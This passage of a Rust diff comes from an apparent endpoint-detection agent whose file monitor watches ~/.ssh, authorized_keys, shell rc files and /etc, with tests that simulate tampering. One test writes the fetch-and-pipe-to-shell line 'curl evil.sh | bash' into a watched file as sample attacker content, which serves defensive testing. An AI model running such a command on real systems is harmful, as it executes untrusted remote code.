         // SAFETY: fd 是调用方持有的有效 fanotify fd；c 是 NUL 结尾的 CString，调用期间一直存活；
-        // dirfd 为 AT_FDCWD，路径按当前目录解析，内核只读路径。
+        // dirfd 为 AT_FDCWD，路径按当前目录解析，内核只读路径；FAN_MARK_DONT_FOLLOW 原子拒绝软链替换。
         let rc = unsafe {
             libc::fanotify_mark(
                 fd,
-                libc::FAN_MARK_ADD | libc::FAN_MARK_ONLYDIR,
+                libc::FAN_MARK_ADD | libc::FAN_MARK_ONLYDIR | libc::FAN_MARK_DONT_FOLLOW,
                 FA_MARK_MASK,
                 libc::AT_FDCWD,
                 c.as_ptr(),
@@ -576,15 +918,21 @@ fn fa_mark_tree(
             fresh.push(dir);
         }
     }
-    fresh
+    (fresh, truncated)
 }
 
 /// 给单个文件打 mark（shell rc 等单文件目标），成功返回 1。
 /// 不加 FAN_MARK_ONLYDIR（那会把文件目标直接拒掉），也不带
 /// FAN_EVENT_ON_CHILD——文件没有子项，事件本来就落在本体上。
-/// 文件被删后内核自动摘 mark，删除事件本身能收到，周期补扫会为重建文件补标。
-fn fa_mark_file(fd: RawFd, path: &str, marked: &mut HashSet<String>) -> usize {
-    if marked.contains(path) {
+/// 文件被删后内核自动摘 mark，删除事件本身能收到，周期补扫会为重建或原子替换的新 inode 补标。
+fn fa_mark_file(
+    fd: RawFd,
+    path: &str,
+    budget: usize,
+    marked: &mut HashSet<String>,
+    parent_marked: &HashSet<String>,
+) -> usize {
+    if marked.contains(path) || marked.len() + parent_marked.len() >= budget {
         return 0;
     }
     let Ok(c) = std::ffi::CString::new(path) else {
@@ -608,16 +956,86 @@ fn fa_mark_file(fd: RawFd, path: &str, marked: &mut HashSet<String>) -> usize {
     }
 }
 
-/// 补标消失又出现的目标，返回新打上 mark 的目录。
+/// 给 `.ssh` 的父目录（用户家目录）打轻量 mark，仅订阅子项创建与移入以发现 `.ssh` 新建。
+fn fa_mark_parent(
+    fd: RawFd,
+    dir: &str,
+    budget: usize,
+    marked: &HashSet<String>,
+    parent_marked: &mut HashSet<String>,
+) -> usize {
+    if marked.contains(dir)
+        || parent_marked.contains(dir)
+        || marked.len() + parent_marked.len() >= budget
+    {
+        return 0;
+    }
+    let Ok(c) = std::ffi::CString::new(dir) else {
+        return 0;
+    };
+    // SAFETY: 同 fa_mark_tree：fd 是有效 fanotify fd，c 是调用期间存活的 NUL 结尾 CString。
+    let rc = unsafe {
+        libc::fanotify_mark(
+            fd,
+            libc::FAN_MARK_ADD | libc::FAN_MARK_ONLYDIR | libc::FAN_MARK_DONT_FOLLOW,
+            FA_PARENT_MARK_MASK,
+            libc::AT_FDCWD,
+            c.as_ptr(),
+        )
+    };
+    if rc == 0 {
+        parent_marked.insert(dir.to_string());
+        1
+    } else {
+        0
+    }
+}
+
+/// 补标消失又出现的目标、此前内核 mark 失败的子目录以及此前因总预算满而截断的根，
+/// 全盘始终受全局 `MAX_TOTAL_WATCHES` 剩余预算约束，返回新打上 mark 的目录。
 fn fa_reconcile(st: &mut FaState) -> Vec<String> {
     st.marked.retain(|path| std::path::Path::new(path).exists());
+    st.parent_marked
+        .retain(|path| std::path::Path::new(path).exists());
     let mut fresh = Vec::new();
     for root in st.roots.clone() {
         if std::path::Path::new(&root).is_file() {
-            fa_mark_file(st.fd, &root, &mut st.marked);
-        } else if std::path::Path::new(&root).is_dir() {
-            fresh.extend(fa_mark_tree(st.fd, &root, MAX_DEPTH, &mut st.marked));
+            // 删后原地重建的文件可能复用同一 inode 号，路径还在不代表 mark 还在；
+            // 直接重打，同一 inode 上 FAN_MARK_ADD 只合并 mask，幂等
+            st.marked.remove(&root);
+            fa_mark_file(
+                st.fd,
+                &root,
+                MAX_TOTAL_WATCHES,
+                &mut st.marked,
+                &st.parent_marked,
+            );
+            st.truncated_roots.remove(&root);
+        } else if open_dir_nofollow(&root).is_ok() {
+            let (added, truncated) = fa_mark_tree(
+                st.fd,
+                &root,
+                MAX_DEPTH,
+                MAX_TOTAL_WATCHES,
+                &mut st.marked,
+                &st.parent_marked,
+            );
+            fresh.extend(added);
+            if truncated {
+                st.truncated_roots.insert(root);
+            } else {
+                st.truncated_roots.remove(&root);
+            }
         }
+    }
+    for parent in ssh_parent_dirs(&st.roots) {
+        fa_mark_parent(
+            st.fd,
+            &parent,
+            MAX_TOTAL_WATCHES,
+            &st.marked,
+            &mut st.parent_marked,
+        );
     }
     fresh
 }
@@ -726,6 +1144,9 @@ fn fa_activity(mask: u64) -> u8 {
     }
 }
 
+/// fanotify 挂载点 fd 缓存上限，避免长期持有过多挂载点 fd 阻塞 umount 或耗尽描述符。
+const MAX_MOUNT_FDS: usize = 64;
+
 /// 按 fsid 找挂载点 fd：遍历 /proc/self/mountinfo，用 statfs 的 f_fsid 与
 /// 事件 fsid 对拍（man fanotify 示例的做法），命中后打开并缓存。
 /// 注意必须 O_RDONLY：实测 WSL2 6.18 内核对 O_PATH 挂载 fd 的
@@ -766,6 +1187,12 @@ fn mount_fd_for(mounts: &mut HashMap<(i32, i32), RawFd>, fsid: (i32, i32)) -> Op
         // SAFETY: c 是 NUL 结尾的 CString，调用期间存活；返回值在下面检查，成功的 fd 交给 mounts 缓存持有。
         let fd = unsafe { libc::open(c.as_ptr(), libc::O_RDONLY | libc::O_CLOEXEC) };
         if fd >= 0 {
+            if mounts.len() >= MAX_MOUNT_FDS {
+                for (_, old_fd) in mounts.drain() {
+                    // SAFETY: mounts 独占已缓存的挂载点 fd，满时清空并逐一关闭。
+                    unsafe { libc::close(old_fd) };
+                }
+            }
             mounts.insert(fsid, fd);
             return Some(fd);
         }
@@ -775,9 +1202,10 @@ fn mount_fd_for(mounts: &mut HashMap<(i32, i32), RawFd>, fsid: (i32, i32)) -> Op
 
 /// 把 FID 记录还原成完整路径：open_by_handle_at 打开句柄，读
 /// /proc/self/fd 符号链接得对象路径；涉名事件（建/删/移动）fid 指向父目录，
-/// 再拼上 name。句柄失效（对象已删）或权限不足（缺 CAP_DAC_READ_SEARCH）返回 None。
-fn fa_resolve(mounts: &mut HashMap<(i32, i32), RawFd>, fid: &Fid) -> Option<String> {
-    let mfd = mount_fd_for(mounts, fid.fsid)?;
+/// 再拼上 name。句柄失效（对象已删）、找不到挂载点或权限不足（缺 CAP_DAC_READ_SEARCH）返回错误。
+fn fa_resolve(mounts: &mut HashMap<(i32, i32), RawFd>, fid: &Fid) -> io::Result<String> {
+    let mfd = mount_fd_for(mounts, fid.fsid)
+        .ok_or_else(|| io::Error::new(io::ErrorKind::NotFound, "找不到挂载点"))?;
     // SAFETY: mfd 是 mount_fd_for 缓存的有效挂载点 fd；fid.fh 来自 fa_parse，从 handle_bytes 字段起
     // 完整覆盖 struct file_handle 的 8 字节头与 handle_bytes 字节的句柄（解析时已校验
     // 20 + handle_bytes ≤ 记录长度），且借用自调用期间存活的读缓冲。内核只读这个结构、
@@ -790,19 +1218,81 @@ fn fa_resolve(mounts: &mut HashMap<(i32, i32), RawFd>, fid: &Fid) -> Option<Stri
         )
     };
     if fd < 0 {
-        return None;
+        let err = io::Error::last_os_error();
+        if matches!(err.raw_os_error(), Some(libc::ESTALE | libc::EBADF))
+            && let Some(old_fd) = mounts.remove(&fid.fsid)
+        {
+            // SAFETY: 句柄或挂载点已失效，移除缓存并关闭独占的旧 fd，下次再按需重建。
+            unsafe { libc::close(old_fd) };
+        }
+        return Err(err);
     }
-    let base = std::fs::read_link(format!("/proc/self/fd/{fd}"))
-        .ok()
-        .map(|p| p.to_string_lossy().into_owned());
+    let base =
+        std::fs::read_link(format!("/proc/self/fd/{fd}")).map(|p| p.to_string_lossy().into_owned());
     // SAFETY: fd 是上面 open_by_handle_at 成功返回、只由本函数持有的 fd，读完链接就关，之后不再使用。
     unsafe { libc::close(fd) };
     let base = base?;
-    Some(if fid.name.is_empty() {
+    Ok(if fid.name.is_empty() {
         base
     } else {
         format!("{}/{}", base.trim_end_matches('/'), fid.name)
     })
+}
+
+/// 拿一个真实目标走一遍还原路径，只有明确没权限（EPERM）才算不可用：
+/// 其他失败可能只是这一个文件系统不支持句柄，不能让整台主机丢掉进程上下文。
+fn fa_check_resolve(targets: &[String]) -> io::Result<()> {
+    let Some((fsid, fh)) = targets.iter().find_map(|t| path_handle(t)) else {
+        return Ok(());
+    };
+    let fid = Fid {
+        fsid,
+        fh: &fh,
+        name: "",
+    };
+    let mut mounts = HashMap::new();
+    let resolved = fa_resolve(&mut mounts, &fid);
+    for mfd in mounts.into_values() {
+        // SAFETY: mounts 是本函数独占的，里面的 fd 由 mount_fd_for 打开，各关一次，之后不再使用。
+        unsafe { libc::close(mfd) };
+    }
+    match resolved {
+        Err(e) if e.raw_os_error() == Some(libc::EPERM) => Err(e),
+        _ => Ok(()),
+    }
+}
+
+/// 路径的 fsid 与文件句柄，布局同 fanotify 的 FID 记录；文件系统不支持句柄返回 None。
+fn path_handle(path: &str) -> Option<((i32, i32), Vec<u8>)> {
+    const HEADER: usize = 8; // u32 handle_bytes + i32 handle_type
+    const MAX_HANDLE: usize = 128; // 内核的 MAX_HANDLE_SZ
+    let c = std::ffi::CString::new(path).ok()?;
+    let mut fh = vec![0u8; HEADER + MAX_HANDLE];
+    fh[..4].copy_from_slice(&(MAX_HANDLE as u32).to_ne_bytes());
+    let mut mount_id = 0;
+    // SAFETY: c 是 NUL 结尾的 CString；fh 开头写明了句柄容量 MAX_HANDLE，缓冲区正好是头部加这么多字节，
+    // 内核最多写这么多，按字节拷贝不要求对齐；mount_id 是栈上独占的 c_int。三者调用期间都存活。
+    let rc = unsafe {
+        libc::name_to_handle_at(
+            libc::AT_FDCWD,
+            c.as_ptr(),
+            fh.as_mut_ptr().cast(),
+            &mut mount_id,
+            0,
+        )
+    };
+    if rc != 0 {
+        return None;
+    }
+    // SAFETY: libc::statfs 只含整数字段，全零是合法值，随后由内核填写。
+    let mut sf: libc::statfs = unsafe { std::mem::zeroed() };
+    // SAFETY: c 是 NUL 结尾的 CString，sf 是栈上独占的 statfs，statfs 只在调用期间写入它。
+    if unsafe { libc::statfs(c.as_ptr(), &mut sf) } != 0 {
+        return None;
+    }
+    // SAFETY: 同 mount_fd_for：f_fsid 就是两个 c_int，读 8 字节不越界，任意位模式都是合法的 i32。
+    let val: [i32; 2] = unsafe { std::ptr::read(&raw const sf.f_fsid as *const [i32; 2]) };
+    Some(((val[0], val[1]), fh))
 }
 
 fn fa_run(mut st: FaState, agent_id: &str, sink: &EventSink, stop: &Stop) {
@@ -856,24 +1346,49 @@ fn fa_run(mut st: FaState, agent_id: &str, sink: &EventSink, stop: &Stop) {
             let Some(fid) = ev.fid else {
                 continue;
             };
-            let Some(path) = fa_resolve(&mut st.mounts, &fid) else {
+            let Ok(path) = fa_resolve(&mut st.mounts, &fid) else {
                 if !st.warned_resolve {
                     st.warned_resolve = true;
                     eprintln!("文件监控: fanotify 句柄解析失败，部分事件缺路径被跳过");
                 }
                 continue;
             };
-            // 新建/移入的子目录动态补打 mark（受深度限制）
+            // 新建/移入的子目录（含家目录下新建的 .ssh 目标根）动态补打 mark（受深度与总预算限制）
             if ev.mask & libc::FAN_ONDIR != 0
                 && ev.mask & (libc::FAN_CREATE | libc::FAN_MOVED_TO) != 0
                 && let Some(d) = rel_depth(&st.roots, &path)
                 && d <= MAX_DEPTH
             {
-                let fresh = fa_mark_tree(st.fd, &path, MAX_DEPTH - d, &mut st.marked);
+                super::sshkeys::notify_if_relevant(&path);
+                // 删后原地重建的目录可能复用同一 inode 号，无法据此判断是否替换过：
+                // 新建/移入一律作废该路径及其子树的打标记录，整棵重打（同一 inode 上重打幂等）
+                let prefix = format!("{path}/");
+                st.marked.retain(|p| *p != path && !p.starts_with(&prefix));
+                let (fresh, truncated) = fa_mark_tree(
+                    st.fd,
+                    &path,
+                    MAX_DEPTH - d,
+                    MAX_TOTAL_WATCHES,
+                    &mut st.marked,
+                    &st.parent_marked,
+                );
+                if truncated
+                    && let Some(owner) = owning_root(&st.roots, &path)
+                    && st.truncated_roots.insert(owner.to_string())
+                {
+                    eprintln!(
+                        "文件监控: fanotify 动态补标 {path} 触及总预算（{MAX_TOTAL_WATCHES}），已标记 {owner} 待余量补标"
+                    );
+                }
                 if !backfill(&fresh, agent_id, sink) {
                     fa_close(st);
                     return;
                 }
+            }
+            // 父目录 mark 仅用于发现 .ssh 新建：只有父目录在 parent_marked 中且不在监控根下的无关子项才跳过，
+            // 符号链接或挂载点解析后与 roots 字面不一致的原有监控事件仍照常上报
+            if fa_is_parent_only_noise(&st.roots, &st.parent_marked, &path) {
+                continue;
             }
             if super::liveness::files_pulse(&path) {
                 continue;
@@ -903,6 +1418,23 @@ fn fa_close(st: FaState) {
     }
 }
 
+/// 判断 fanotify 事件是否属于家目录 parent mark 产生的无关子项噪音：
+/// 只有当事件路径的父目录在 `parent_marked` 里、且该路径不在任何监控根下时才跳过；
+/// 其余事件（如符号链接、bind mount 解析后不匹配 `roots` 前缀的目标事件）保持原样上报。
+fn fa_is_parent_only_noise(roots: &[String], parent_marked: &HashSet<String>, path: &str) -> bool {
+    if parent_marked.is_empty() {
+        return false;
+    }
+    let trimmed = path.trim_end_matches('/');
+    let Some(parent) = std::path::Path::new(trimmed)
+        .parent()
+        .map(|p| p.to_string_lossy())
+    else {
+        return false;
+    };
+    parent_marked.contains(parent.as_ref()) && rel_depth(roots, trimmed).is_none()
+}
+
 // ---------------- 事件组装 ----------------
 
 /// 新挂上的目录里已有的文件补报为新建。目录是启动后才出现的（攻击者 `mkdir -p ~/.ssh`
@@ -926,6 +1458,7 @@ fn backfill(dirs: &[String], agent_id: &str, sink: &EventSink) -> bool {
 
 /// inotify 路径的事件：只有路径与动作，没有进程上下文。
 fn file_event(agent_id: &str, path: &str, activity: u8) -> AgentEvent {
+    super::sshkeys::notify_if_relevant(path);
     let raw = serde_json::json!({
         "activity_id": activity,
         "file": { "path": path },
@@ -936,6 +1469,7 @@ fn file_event(agent_id: &str, path: &str, activity: u8) -> AgentEvent {
 /// fanotify 路径的事件：按元数据里的肇事者 pid 回填进程上下文。
 /// 进程可能已退场（写后即退），/proc 读不到就给空字段，路径事件仍要上报。
 fn file_event_proc(agent_id: &str, path: &str, activity: u8, pid: u32) -> AgentEvent {
+    super::sshkeys::notify_if_relevant(path);
     let exe = std::fs::read_link(format!("/proc/{pid}/exe"))
         .map(|p| p.to_string_lossy().into_owned())
         .unwrap_or_default();
@@ -943,7 +1477,7 @@ fn file_event_proc(agent_id: &str, path: &str, activity: u8, pid: u32) -> AgentE
         .map(|s| s.trim().to_string())
         .unwrap_or_default();
     let username = username_of(pid);
-    let raw = serde_json::json!({
+    let mut raw = serde_json::json!({
         "activity_id": activity,
         "file": { "path": path },
         "process": {
@@ -952,6 +1486,9 @@ fn file_event_proc(agent_id: &str, path: &str, activity: u8, pid: u32) -> AgentE
             "file": { "path": exe },
         },
     });
+    if let Some(Some(session)) = super::sshsession::of(pid, None) {
+        raw["login_session"] = (*session).clone();
+    }
     base_event(agent_id, raw, username)
 }
 
@@ -1003,10 +1540,18 @@ mod tests {
         std::fs::create_dir(&dir).unwrap();
         let dir_s = dir.to_str().unwrap().to_string();
 
-        let (fd, watched) = ino_init(std::slice::from_ref(&dir_s)).unwrap();
+        let (fd, watched, truncated) = ino_init(std::slice::from_ref(&dir_s)).unwrap();
         let (sink, mut rx) = test_sink();
         std::thread::spawn(move || {
-            ino_run(fd, watched, vec![dir_s], "agent-t", &sink, &Stop::default())
+            ino_run(
+                fd,
+                watched,
+                truncated,
+                vec![dir_s],
+                "agent-t",
+                &sink,
+                &Stop::default(),
+            )
         });
 
         std::fs::write(dir.join("evil.txt"), b"x").unwrap();
@@ -1045,9 +1590,11 @@ mod tests {
         let targets = vec![dir.to_str().unwrap().to_string()];
         let (sink, mut rx) = test_sink();
         let start = || {
-            let (fd, watched) = ino_init(&targets).unwrap();
+            let (fd, watched, truncated) = ino_init(&targets).unwrap();
             let (targets, sink) = (targets.clone(), sink.clone());
-            Worker::spawn(move |stop| ino_run(fd, watched, targets, "agent-t", &sink, stop))
+            Worker::spawn(move |stop| {
+                ino_run(fd, watched, truncated, targets, "agent-t", &sink, stop)
+            })
         };
 
         let first = start();
@@ -1082,10 +1629,18 @@ mod tests {
         std::fs::create_dir(&dir).unwrap();
         let dir_s = dir.to_str().unwrap().to_string();
 
-        let (fd, watched) = ino_init(std::slice::from_ref(&dir_s)).unwrap();
+        let (fd, watched, truncated) = ino_init(std::slice::from_ref(&dir_s)).unwrap();
         let (sink, mut rx) = test_sink();
         std::thread::spawn(move || {
-            ino_run(fd, watched, vec![dir_s], "agent-t", &sink, &Stop::default())
+            ino_run(
+                fd,
+                watched,
+                truncated,
+                vec![dir_s],
+                "agent-t",
+                &sink,
+                &Stop::default(),
+            )
         });
 
         // 运行中新建的子目录应被动态补挂；稍等事件循环处理完再写文件
@@ -1116,10 +1671,18 @@ mod tests {
             late.to_string_lossy().into_owned(),
         ];
 
-        let (fd, watched) = ino_init(&targets).unwrap();
+        let (fd, watched, truncated) = ino_init(&targets).unwrap();
         let (sink, mut rx) = test_sink();
         std::thread::spawn(move || {
-            ino_run(fd, watched, targets, "agent-t", &sink, &Stop::default())
+            ino_run(
+                fd,
+                watched,
+                truncated,
+                targets,
+                "agent-t",
+                &sink,
+                &Stop::default(),
+            )
         });
 
         std::fs::create_dir(&late).unwrap();
@@ -1146,10 +1709,18 @@ mod tests {
             late.to_string_lossy().into_owned(),
         ];
 
-        let (fd, watched) = ino_init(&targets).unwrap();
+        let (fd, watched, truncated) = ino_init(&targets).unwrap();
         let (sink, mut rx) = test_sink();
         std::thread::spawn(move || {
-            ino_run(fd, watched, targets, "agent-t", &sink, &Stop::default())
+            ino_run(
+                fd,
+                watched,
+                truncated,
+                targets,
+                "agent-t",
+                &sink,
+                &Stop::default(),
+            )
         });
 
         std::fs::create_dir(&late).unwrap();
@@ -1177,11 +1748,16 @@ mod tests {
         std::fs::create_dir_all(dir.join("a/b/c/d/e")).unwrap();
 
         let root = dir.to_str().unwrap();
-        let shallow = collect_subdirs(root, 2);
+        let (shallow, trunc_shallow) = collect_subdirs(root, 2, MAX_TOTAL_WATCHES);
         assert_eq!(shallow.len(), 3, "限深 2 层只应收 root、a、a/b");
-        let full = collect_subdirs(root, 99);
+        assert!(!trunc_shallow);
+        let (full, trunc_full) = collect_subdirs(root, 99, MAX_TOTAL_WATCHES);
         assert_eq!(full.len(), 6, "全深度应收齐 6 层目录");
-        assert_eq!(collect_subdirs("/nonexistent/openxdr", 4).len(), 1);
+        assert!(!trunc_full);
+        let (missing, trunc_missing) =
+            collect_subdirs("/nonexistent/openxdr", 4, MAX_TOTAL_WATCHES);
+        assert!(missing.is_empty());
+        assert!(!trunc_missing);
 
         let _ = std::fs::remove_dir_all(&dir);
     }
@@ -1191,9 +1767,114 @@ mod tests {
         let roots = vec!["/etc".to_string(), "/etc/ssh".to_string()];
         assert_eq!(rel_depth(&roots, "/etc/ssh/sshd_config.d/x"), Some(2));
         assert_eq!(rel_depth(&roots, "/etc/cron.d"), Some(1));
+        assert_eq!(rel_depth(&roots, "/etc/ssh"), Some(0));
         assert_eq!(rel_depth(&roots, "/var/log/x"), None);
         // /etcfoo 只是字符串前缀，不是目录前缀
         assert_eq!(rel_depth(&roots, "/etcfoo/x"), None);
+    }
+
+    #[test]
+    fn watch_picks_up_newly_created_user_ssh_dir_via_parent() {
+        let dir = temp_root("user-ssh");
+        let _ = std::fs::remove_dir_all(&dir);
+        let alice_home = dir.join("alice");
+        std::fs::create_dir_all(&alice_home).unwrap();
+        let ssh_dir = alice_home.join(".ssh");
+        let targets = vec![ssh_dir.to_string_lossy().into_owned()];
+
+        assert_eq!(
+            ssh_parent_dirs(&targets),
+            vec![alice_home.to_string_lossy().into_owned()]
+        );
+
+        let (fd, watched, truncated) = ino_init(&targets).unwrap();
+        let (sink, mut rx) = test_sink();
+        std::thread::spawn(move || {
+            ino_run(
+                fd,
+                watched,
+                truncated,
+                targets,
+                "agent-t",
+                &sink,
+                &Stop::default(),
+            )
+        });
+
+        // 家目录下普通文件与无关子目录不应产生监控噪音
+        std::fs::write(alice_home.join("notes.txt"), b"hello").unwrap();
+        std::fs::create_dir(alice_home.join("work")).unwrap();
+        std::fs::write(alice_home.join("work").join("main.rs"), b"fn main(){}").unwrap();
+        assert!(
+            paths_within(&mut rx, 60).is_empty(),
+            "家目录无关文件不应上报"
+        );
+
+        // 启动时尚不存在的 ~/.ssh 新建并追加 authorized_keys，无需等待周期扫描即可补挂并捕获
+        std::fs::create_dir(&ssh_dir).unwrap();
+        std::thread::sleep(std::time::Duration::from_millis(20));
+        let ak = ssh_dir.join("authorized_keys");
+        std::fs::write(&ak, b"ssh-ed25519 AAAA test@host\n").unwrap();
+
+        let ev = rx
+            .blocking_recv()
+            .expect("新建 ~/.ssh 后写入的 authorized_keys 应立即上报");
+        let v: serde_json::Value = serde_json::from_str(&ev.raw_json).unwrap();
+        assert_eq!(v["file"]["path"], ak.to_str().unwrap());
+
+        let _ = std::fs::remove_dir_all(&dir);
+    }
+
+    #[test]
+    fn fa_parent_noise_filter_preserves_non_parent_unmatched_events() {
+        let roots = vec![
+            "/etc".to_string(),
+            "/var/spool/cron".to_string(),
+            "/home/alice/.ssh".to_string(),
+            "/home/alice/.bashrc".to_string(),
+        ];
+        let parent_marked = HashSet::from(["/home/alice".to_string()]);
+
+        // 家目录 parent mark 下的无关普通文件与无关子目录应被过滤
+        assert!(fa_is_parent_only_noise(
+            &roots,
+            &parent_marked,
+            "/home/alice/notes.txt"
+        ));
+        assert!(fa_is_parent_only_noise(
+            &roots,
+            &parent_marked,
+            "/home/alice/work"
+        ));
+
+        // 家目录下属于监控根的 .ssh、.bashrc 及其子文件不应被过滤
+        assert!(!fa_is_parent_only_noise(
+            &roots,
+            &parent_marked,
+            "/home/alice/.ssh"
+        ));
+        assert!(!fa_is_parent_only_noise(
+            &roots,
+            &parent_marked,
+            "/home/alice/.bashrc"
+        ));
+        assert!(!fa_is_parent_only_noise(
+            &roots,
+            &parent_marked,
+            "/home/alice/.ssh/authorized_keys"
+        ));
+
+        // 不在 roots 字面下、但也不是 parent mark 产生的事件（如符号链接/bind mount 解析后的真实路径）必须保留上报
+        assert!(!fa_is_parent_only_noise(
+            &roots,
+            &parent_marked,
+            "/data/spool/cron/root"
+        ));
+        assert!(!fa_is_parent_only_noise(
+            &roots,
+            &parent_marked,
+            "/mnt/rootfs/etc/passwd"
+        ));
     }
 
     #[test]
@@ -1245,10 +1926,20 @@ mod tests {
         std::fs::write(&file, b"x").unwrap();
         let file_s = file.to_str().unwrap().to_string();
 
-        let (fd, watched) = ino_init(std::slice::from_ref(&file_s)).unwrap();
+        let (fd, watched, truncated) = ino_init(std::slice::from_ref(&file_s)).unwrap();
         let (sink, mut rx) = test_sink();
         let roots = vec![file_s.clone()];
-        std::thread::spawn(move || ino_run(fd, watched, roots, "agent-t", &sink, &Stop::default()));
+        std::thread::spawn(move || {
+            ino_run(
+                fd,
+                watched,
+                truncated,
+                roots,
+                "agent-t",
+                &sink,
+                &Stop::default(),
+            )
+        });
 
         std::fs::write(&file, b"curl evil.sh | bash").unwrap();
 
@@ -1392,5 +2083,220 @@ mod tests {
         assert_eq!(v["process"]["pid"], pid);
         assert!(!v["process"]["name"].as_str().unwrap().is_empty());
         assert!(!v["process"]["file"]["path"].as_str().unwrap().is_empty());
+    }
+
+    #[test]
+    fn collect_subdirs_skips_symlinks_and_enforces_limit() {
+        let base =
+            std::env::temp_dir().join(format!("openxdr-fswatch-subdirs-{}", uuid::Uuid::new_v4()));
+        let root = base.join("root");
+        let outside = base.join("outside");
+        let outside_child = outside.join("secret");
+        std::fs::create_dir_all(root.join("real/sub")).unwrap();
+        std::fs::create_dir_all(&outside_child).unwrap();
+        // 指向外部目录的符号链接与指向自身的循环符号链接
+        std::os::unix::fs::symlink(&outside, root.join("link_out")).unwrap();
+        std::os::unix::fs::symlink(&root, root.join("link_loop")).unwrap();
+
+        let (found, truncated_normal) =
+            collect_subdirs(&root.to_string_lossy(), 4, MAX_TOTAL_WATCHES);
+        assert!(!truncated_normal);
+        assert!(
+            found.iter().any(|p| p.ends_with("/real/sub")),
+            "真实子目录应被收集：{found:?}"
+        );
+        assert!(
+            !found
+                .iter()
+                .any(|p| p.contains("link_out") || p.contains("link_loop")),
+            "符号链接目录不得被遍历：{found:?}"
+        );
+
+        // 根目录本身若是软链，也必须直接拦截（open O_NOFOLLOW）
+        let link_root = base.join("root_symlink");
+        std::os::unix::fs::symlink(&root, &link_root).unwrap();
+        let (from_link, _) = collect_subdirs(&link_root.to_string_lossy(), 4, MAX_TOTAL_WATCHES);
+        assert!(from_link.is_empty(), "软链根目录不得被收集：{from_link:?}");
+
+        // 构造多个兄弟子目录，验证超过上限时会被截断并明确返回 truncated = true
+        for i in 0..10 {
+            std::fs::create_dir_all(root.join(format!("d{i}"))).unwrap();
+        }
+        let (limited, truncated) = collect_subdirs(&root.to_string_lossy(), 4, 5);
+        assert_eq!(limited.len(), 5, "目录总数不得超过上限：{limited:?}");
+        assert!(truncated, "超预算时必须返回 truncated = true");
+
+        let _ = std::fs::remove_dir_all(&base);
+    }
+
+    #[test]
+    fn ino_global_budget_truncates_and_reconcile_recovers_when_budget_frees() {
+        let base =
+            std::env::temp_dir().join(format!("openxdr-fswatch-budget-{}", uuid::Uuid::new_v4()));
+        let root_a = base.join("a");
+        let root_b = base.join("b");
+        for i in 0..3 {
+            std::fs::create_dir_all(root_a.join(format!("sa{i}"))).unwrap();
+            std::fs::create_dir_all(root_b.join(format!("sb{i}"))).unwrap();
+        }
+        let targets = vec![
+            root_a.to_string_lossy().into_owned(),
+            root_b.to_string_lossy().into_owned(),
+        ];
+
+        // 两个根总计 8 个目录（各 4 个），全局总预算设为 6：
+        // root_a 拿 4 个，root_b 只能拿到剩余 2 个并记入 truncated_roots
+        let (fd, mut watched, mut truncated_roots) = ino_init_with_budget(&targets, 6).unwrap();
+        assert_eq!(watched.len(), 6, "全局 watch 总数不得超过总预算 6");
+        assert!(
+            truncated_roots.contains(&targets[1]),
+            "被截断的根应登记到 truncated_roots：{truncated_roots:?}"
+        );
+
+        // 模拟腾出余量（预算放宽到 10，或旧 watch 释放）后，reconcile 必须对截断过的根补挂剩余目录
+        let fresh = ino_reconcile(fd, &targets, &mut watched, &mut truncated_roots, 10);
+        assert_eq!(fresh.len(), 2, "应补挂之前漏掉的 2 个子目录：{fresh:?}");
+        assert_eq!(watched.len(), 8);
+        assert!(
+            truncated_roots.is_empty(),
+            "补挂完整后应清除 truncated_roots：{truncated_roots:?}"
+        );
+
+        // SAFETY: 测试独占 fd，结束前关闭
+        unsafe { libc::close(fd) };
+        let _ = std::fs::remove_dir_all(&base);
+    }
+
+    #[test]
+    fn wide_directory_bounds_stack_memory_by_remaining_budget() {
+        let base =
+            std::env::temp_dir().join(format!("openxdr-fswatch-wide-{}", uuid::Uuid::new_v4()));
+        std::fs::create_dir_all(&base).unwrap();
+        // 在单层宽目录下创建 200 个兄弟子目录，但预算只给 12
+        for i in 0..200 {
+            std::fs::create_dir(base.join(format!("child_{i:03}"))).unwrap();
+        }
+
+        let (found, truncated, peak_stack) =
+            collect_subdirs_tracked(&base.to_string_lossy(), MAX_DEPTH, 12, |_| false);
+        assert!(truncated, "宽目录超预算必须标记 truncated = true");
+        assert_eq!(found.len(), 12, "返回目录数不得超过剩余预算 12");
+        assert!(
+            peak_stack <= 12,
+            "宽目录遍历栈峰值 {peak_stack} 不得超过剩余预算 12，防止把海量孩子压进 stack"
+        );
+
+        let _ = std::fs::remove_dir_all(&base);
+    }
+
+    /// 无权按句柄还原路径时（非 root、非特权容器）当场拒绝 fanotify，不等自检静默再切换
+    #[test]
+    fn fanotify_is_rejected_without_handle_permission() {
+        let dir = temp_root("handle");
+        std::fs::create_dir_all(&dir).unwrap();
+        let path = dir.to_str().unwrap().to_string();
+        let Some((fsid, fh)) = path_handle(&path) else {
+            return; // 这个文件系统不支持句柄
+        };
+        let mut mounts = HashMap::new();
+        let resolved = fa_resolve(
+            &mut mounts,
+            &Fid {
+                fsid,
+                fh: &fh,
+                name: "",
+            },
+        );
+        let denied = matches!(&resolved, Err(e) if e.raw_os_error() == Some(libc::EPERM));
+        match fa_setup(std::slice::from_ref(&path)) {
+            Ok((st, _)) => {
+                assert!(!denied, "没权限还原路径，不该用 fanotify");
+                fa_close(st);
+            }
+            Err(e) if denied => assert_eq!(e.raw_os_error(), Some(libc::EPERM)),
+            Err(_) => {} // 这台机器的 fanotify 本来就用不了
+        }
+        if let Ok(p) = resolved {
+            assert_eq!(p, path);
+        }
+        for fd in mounts.into_values() {
+            // SAFETY: mounts 独占这些挂载点 fd，测试结束时逐一关闭。
+            unsafe { libc::close(fd) };
+        }
+        let _ = std::fs::remove_dir_all(&dir);
+    }
+
+    /// rm -rf 子目录再原地 mkdir：ext4 常复用同一 inode 号，新目录也必须重新打标，
+    /// 里面的写入照常上报。需要 root（非 root 拿不到 fanotify 句柄解析权限，直接跳过）
+    #[test]
+    fn fanotify_remarks_dir_recreated_in_place() {
+        let dir = temp_root("fa-recreate");
+        let sub = dir.join("sub");
+        let _ = std::fs::remove_dir_all(&dir);
+        std::fs::create_dir_all(sub.join("deep")).unwrap();
+        let Ok((st, _)) = fa_setup(&[dir.to_string_lossy().into_owned()]) else {
+            let _ = std::fs::remove_dir_all(&dir);
+            return;
+        };
+        let (sink, mut rx) = test_sink();
+        let worker = Worker::spawn(move |stop| fa_run(st, "agent-t", &sink, stop));
+
+        std::fs::remove_dir_all(&sub).unwrap();
+        std::fs::create_dir_all(sub.join("deep")).unwrap();
+        paths_within(&mut rx, 300);
+
+        let shallow = sub.join("evil");
